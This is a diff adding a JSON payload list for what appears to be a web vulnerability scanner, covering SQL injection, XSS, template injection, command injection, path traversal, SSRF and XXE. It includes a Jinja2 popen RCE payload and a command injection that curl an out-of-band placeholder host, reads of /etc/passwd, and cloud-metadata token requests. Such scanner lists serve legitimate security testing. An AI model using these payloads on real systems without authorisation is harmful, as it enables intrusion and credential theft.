@@ -1,0 +1,324 @@
+{
+  "sqli": [
+    {
+      "name": "Error-Based: Basic Single Quote",
+      "type": "error-based",
+      "value": "'",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Error-Based: Basic Double Quote",
+      "type": "error-based",
+      "value": "\"",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Error-Based: Basic Comment",
+      "type": "error-based",
+      "value": "'-- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Error-Based: Stacked Query (MySQL)",
+      "type": "error-based",
+      "value": "'; SELECT 1; --",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Error-Based: Pound Comment (MySQL)",
+      "type": "error-based",
+      "value": "'#",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Boolean-Based: Single Quote",
+      "type": "boolean-based",
+      "value_true": "' AND '1'='1",
+      "value_false": "' AND '1'='2",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Boolean-Based: Integer",
+      "type": "boolean-based",
+      "value_true": " AND 1=1",
+      "value_false": " AND 1=2",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Boolean-Based: Double Quote Comment",
+      "type": "boolean-based",
+      "value_true": "\" OR \"1\"=\"1\" -- ",
+      "value_false": "\" OR \"1\"=\"2\" -- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "UNION-Based: Column Count Probe",
+      "type": "union-based",
+      "value": "' ORDER BY 25-- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "UNION-Based: Basic Payload (3 cols)",
+      "type": "union-based",
+      "value": "' UNION SELECT NULL,NULL,NULL-- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Time-Based: Blind 5s (MySQL)",
+      "type": "time-based",
+      "value": "' AND (SELECT 1 FROM (SELECT(SLEEP(5)))a)-- ",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Time-Based: Blind 5s (PostgreSQL)",
+      "type": "time-based",
+      "value": "'; SELECT pg_sleep(5)--",
+      "tech": "postgresql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Time-Based: Blind 5s (SQL Server)",
+      "type": "time-based",
+      "value": "'; WAITFOR DELAY '0:0:5'--",
+      "tech": "mssql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Time-Based: Blind 5s (Oracle)",
+      "type": "time-based",
+      "value": "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)",
+      "tech": "oracle",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Inline Comment",
+      "type": "waf-bypass",
+      "value": "1'/**/OR/**/'1'='1",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Case Variation",
+      "type": "waf-bypass",
+      "value": "1' oR '1'='1",
+      "cwe": "CWE-89"
+    }
+  ],
+  "xss": [
+    {
+      "name": "Stored XSS: Comment Probe",
+      "type": "stored",
+      "value": "<!-- StoredXSSProbe-{{nonce}} -->",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Classic Alert",
+      "type": "basic-poc",
+      "value": "<script>alert('XSS-1')</script>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Image Error",
+      "type": "basic-poc",
+      "value": "<img src=x onerror=alert('XSS-2')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "SVG Onload",
+      "type": "basic-poc",
+      "value": "<svg/onload=alert('XSS-3')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Iframe Javascript URI",
+      "type": "basic-poc",
+      "value": "<iframe src=\"javascript:alert('XSS-4')\">",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Body Onload Bypass",
+      "type": "attribute-based",
+      "value": "'\"><body onload=alert('XSS-5')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Case Variation Bypass",
+      "type": "waf-bypass",
+      "value": "<ScRiPt>alert('XSS-6')</sCrIpT>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Div Onmouseover",
+      "type": "attribute-based",
+      "value": "<div onmouseover=\"alert('XSS-7')\">XSS</div>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Anchor Href JS",
+      "type": "attribute-based",
+      "value": "<a href=\"javascript:alert('XSS-8')\">XSS</a>",
+      "cwe": "CWE-79"
+    }
+  ],
+  "ssti": [
+    {
+      "name": "Jinja2 Math Probe",
+      "engine": "Jinja2",
+      "tech": "Jinja2",
+      "type": "math-based",
+      "value": "{{7*7}}",
+      "expected": "49",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "FreeMarker Math Probe",
+      "engine": "FreeMarker",
+      "tech": "FreeMarker",
+      "type": "math-based",
+      "value": "${7*7}",
+      "expected": "49",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "ERB/Ruby Math Probe",
+      "engine": "ERB",
+      "tech": "ERB",
+      "type": "math-based",
+      "value": "<%= 7*7 %>",
+      "expected": "49",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "Jinja2 RCE via OAST",
+      "engine": "Jinja2",
+      "tech": "Jinja2",
+      "type": "rce-poc",
+      "value": "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('curl http://{{oob_url}}').read() }}",
+      "cwe": "CWE-94"
+    }
+  ],
+  "command_injection": [
+    {
+      "name": "Pipe to whoami (Linux)",
+      "type": "blind",
+      "value": "| whoami",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Semicolon to whoami (Linux)",
+      "type": "blind",
+      "value": "; whoami",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Ampersand to whoami (Windows)",
+      "type": "blind",
+      "value": "& whoami &",
+      "os": "windows",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Time-Based Blind Ping (Linux)",
+      "type": "time-based",
+      "value": "& ping -c 5 127.0.0.1",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Time-Based Blind Ping (Windows)",
+      "type": "time-based",
+      "value": "& ping -n 5 127.0.0.1",
+      "os": "windows",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "OAST Interaction (Curl/Linux)",
+      "type": "oob",
+      "value": "; curl http://{{oob_url}}",
+      "os": "linux",
+      "cwe": "CWE-78"
+    }
+  ],
+  "lfi": [
+    {
+      "name": "Linux /etc/passwd",
+      "type": "linux",
+      "value": "../../../../../../../../../etc/passwd",
+      "expected": "root:x:0:0:",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "Windows boot.ini",
+      "type": "windows",
+      "value": "../../../../../../../../../boot.ini",
+      "expected": "[boot loader]",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "Windows hosts file",
+      "type": "windows",
+      "value": "..\\..\\Windows\\System32\\drivers\\etc\\hosts",
+      "expected": "localhost",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "PHP Filter Wrapper",
+      "type": "php-wrapper",
+      "value": "php://filter/convert.base64-encode/resource=index.php",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "Traversal Bypass (..//)",
+      "type": "waf-bypass",
+      "value": "....//....//....//....//etc/passwd",
+      "expected": "root:x:0:0:",
+      "cwe": "CWE-22"
+    }
+  ],
+  "ssrf": [
+    {
+      "name": "OOB Interaction (HTTP)",
+      "type": "oob",
+      "value": "http://{{oob_domain}}",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "Localhost Interaction",
+      "type": "inband",
+      "value": "http://127.0.0.1/",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "Cloud Metadata v1",
+      "type": "inband",
+      "value": "http://169.254.169.254/latest/meta-data/",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "Cloud Metadata v2 Token",
+      "type": "inband",
+      "value": "http://169.254.169.254/latest/api/token",
+      "cwe": "CWE-918"
+    }
+  ],
+
+  "xxe": [
+    {
+      "name": "XXE: File Disclosure (Linux)",
+      "type": "inband",
+      "value": "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>",
+      "expected": "root:x:0:0:",
+      "cwe": "CWE-611"
+    },
+    {
+      "name": "XXE: OOB Interaction",
+      "type": "oob",
+      "value": "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % remote SYSTEM \"http://{{oob_url}}/xxe_test\"> %remote;]><root>test</root>",
+      "cwe": "CWE-611"
+    }
+  ]
+}
